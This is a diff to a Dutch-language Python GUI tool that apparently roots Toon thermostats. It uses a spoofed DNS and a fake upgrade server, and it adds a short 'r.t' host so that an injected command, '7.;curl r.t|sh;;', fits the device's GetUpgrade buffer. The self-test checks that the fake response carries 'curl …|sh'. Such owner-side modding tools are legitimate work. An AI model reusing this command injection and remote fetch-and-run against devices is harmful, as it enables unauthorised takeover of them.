@@ -22,7 +22,12 @@ import webbrowser
 import requests
 
 from toon_root import __version__
-from toon_root.dns_server import LocalDNSServer, is_self_loop_upstream, parse_dns_query
+from toon_root.dns_server import (
+    SHORT_PAYLOAD_DOMAIN,
+    LocalDNSServer,
+    is_self_loop_upstream,
+    parse_dns_query,
+)
 from toon_root.http_servers import (
     PAYLOAD_BASE_URL_TOKEN,
     ToonRootRuntime,
@@ -180,11 +185,12 @@ def build_payload_timeout_guidance(
 
     if major_ver is not None and major_ver < 5:
         port_hint = (
-            "• Payload-poort staat op 31080: zet Payload-poort op Tab 1 naar 80 voor de kortste curl-injectie (zonder ':31080'), "
-            "want sommige 4.9.x builds verwerken een lange poort-string in GetUpgrade niet."
+            "• Payload-poort staat niet op 80: zet Payload-poort op Tab 1 naar 80 voor de kortste 16-teken curl-string (`7.;curl r.t|sh;;`), "
+            "want de GetUpgrade-buffer op Toon (met name 4.9.x) breekt af als de string te lang wordt (zoals met IP + ':31080')."
             if int(payload_port) != 80
-            else "• Klik op 'Windows Firewall Openzetten' (voor TCP/80) of pauzeer aparte antivirus-firewalls. "
-            "Wordt poort 80 toch geblokkeerd door router/PC? Zet Payload-poort op Tab 1 op 31080."
+            else "• Standaard gebruikt Toon de 16-teken host `r.t` (`7.;curl r.t|sh;;`) via onze DNS-server. "
+            "Gebruik je een hotspot/router die `1.0.0.1` routeert naar je laptop, vink dan op Tab 1 eventueel 'Korte injectie 1.1' aan. "
+            "Klik ook op 'Windows Firewall Openzetten' (voor TCP/80) of pauzeer aparte antivirus-firewalls."
         )
         return (
             "warn",
@@ -230,25 +236,30 @@ def run_local_self_test(
     dns_host: str = "127.0.0.1",
     sc_host: str = "127.0.0.1",
     payload_host: str = "127.0.0.1",
+    inject_host: str = SHORT_PAYLOAD_DOMAIN,
 ) -> list[tuple[bool, str]]:
     """Voer een non-destructieve lokale test uit tegen DNS, Service Center en Payload-server."""
     results: list[tuple[bool, str]] = []
 
-    # 1. DNS test (feed.hae.int -> laptop_ip)
+    # 1. DNS test (feed.hae.int & korte r.t host -> laptop_ip)
     try:
-        tx_id = 0xBEEF
-        qname_bytes = b"\x04feed\x03hae\x03int\x00"
-        query_pkt = struct.pack("!HHHHHH", tx_id, 0x0100, 1, 0, 0, 0) + qname_bytes + struct.pack("!HH", 1, 1)
-        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
-            sock.settimeout(2.0)
-            sock.sendto(query_pkt, (dns_host, dns_port))
-            resp, _ = sock.recvfrom(4096)
-        parsed = parse_dns_query(resp)
         expected_ip_bytes = socket.inet_aton(laptop_ip)
-        if parsed.tx_id == tx_id and resp.endswith(expected_ip_bytes):
-            results.append((True, f"DNS {dns_host}:{dns_port} OK — feed.hae.int -> {laptop_ip}"))
-        else:
-            results.append((False, f"DNS {dns_host}:{dns_port} gaf onverwacht antwoord terug."))
+        dns_domains: list[tuple[int, str, bytes]] = [
+            (0xBEEF, "feed.hae.int", b"\x04feed\x03hae\x03int\x00"),
+        ]
+        if inject_host == SHORT_PAYLOAD_DOMAIN:
+            dns_domains.append((0xBEF0, SHORT_PAYLOAD_DOMAIN, b"\x01r\x01t\x00"))
+        for tx_id, dom_label, qname_bytes in dns_domains:
+            query_pkt = struct.pack("!HHHHHH", tx_id, 0x0100, 1, 0, 0, 0) + qname_bytes + struct.pack("!HH", 1, 1)
+            with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
+                sock.settimeout(2.0)
+                sock.sendto(query_pkt, (dns_host, dns_port))
+                resp, _ = sock.recvfrom(4096)
+            parsed = parse_dns_query(resp)
+            if parsed.tx_id == tx_id and resp.endswith(expected_ip_bytes):
+                results.append((True, f"DNS {dns_host}:{dns_port} OK — {dom_label} -> {laptop_ip}"))
+            else:
+                results.append((False, f"DNS {dns_host}:{dns_port} gaf onverwacht antwoord voor {dom_label}."))
     except Exception as exc:
         results.append((False, f"DNS {dns_host}:{dns_port} test mislukt: {exc}"))
 
@@ -281,7 +292,7 @@ def run_local_self_test(
             headers=headers,
             timeout=2.0,
         )
-        expected_inject = f"curl {laptop_ip}|sh" if int(payload_port) == 80 else f"curl {laptop_ip}:{int(payload_port)}|sh"
+        expected_inject = f"curl {inject_host}|sh" if int(payload_port) == 80 else f"curl {inject_host}:{int(payload_port)}|sh"
         if (
             r_upg.status_code == 200
             and "<DoUpgrade>true</DoUpgrade>" in r_upg.text
@@ -721,6 +732,13 @@ class ToonRootGUI:
             text="Kies Vrije Poort",
             command=self._pick_free_payload_port,
         ).grid(row=1, column=5, columnspan=2, sticky="e", padx=4, pady=(2, 0))
+        self.use_1_1_inject_var = tk.BooleanVar(value=False)
+        ttk.Checkbutton(
+            ip_frame,
+            text="Gebruik klassieke '1.1' (1.0.0.1) injectie i.p.v. DNS 'r.t' (beide 16 tekens; 1.1 vereist hotspot/static route naar laptop)",
+            variable=self.use_1_1_inject_var,
+            style="Card.TCheckbutton",
+        ).grid(row=2, column=0, columnspan=7, sticky="w", padx=4, pady=(2, 0))
 
         checks_box = ttk.LabelFrame(tab, text="Preflight Controles (Automatische Diagnose)", padding=10)
         checks_box.pack(fill="both", expand=True)
@@ -4397,6 +4415,7 @@ class ToonRootGUI:
                 listen_ip=sc_bind_ip,
                 payload_listen_ip=pl_bind_ip,
                 prefer_latest_extra_apps=bool(self.prefer_latest_extra_var.get()),
+                inject_host=("1.1" if self.use_1_1_inject_var.get() else SHORT_PAYLOAD_DOMAIN),
             )
 
             try:
@@ -4476,6 +4495,7 @@ class ToonRootGUI:
         )
         sc_port = self.toon_runtime.bound_sc_port or 31080
         pl_port = self.toon_runtime.bound_payload_port or sc_port
+        inj_host = self.toon_runtime.inject_host
 
         self._selftest_busy = True
         self.btn_selftest.configure(state="disabled")
@@ -4490,6 +4510,7 @@ class ToonRootGUI:
                 dns_host=dns_host,
                 sc_host=sc_host,
                 payload_host=pl_host,
+                inject_host=inj_host,
             )
 
         def _done(results: list[tuple[bool, str]]) -> None:
@@ -4568,6 +4589,8 @@ class ToonRootGUI:
                 self.prefer_latest_extra_var.set(data["prefer_latest_extra_apps"])
             if isinstance(data.get("extra_ui_auto_switch"), bool):
                 self.extra_ui_auto_switch_var.set(data["extra_ui_auto_switch"])
+            if isinstance(data.get("use_1_1_inject"), bool):
+                self.use_1_1_inject_var.set(data["use_1_1_inject"])
             self._refresh_extra_ui_controls()
         finally:
             self._loading_settings = False
@@ -4750,6 +4773,7 @@ class ToonRootGUI:
             "extra_ui": self.extra_ui_var.get(),
             "prefer_latest_extra_apps": bool(self.prefer_latest_extra_var.get()),
             "extra_ui_auto_switch": bool(self.extra_ui_auto_switch_var.get()),
+            "use_1_1_inject": bool(self.use_1_1_inject_var.get()),
         }
         try:
             with open(self._settings_path, "w", encoding="utf-8") as fh:
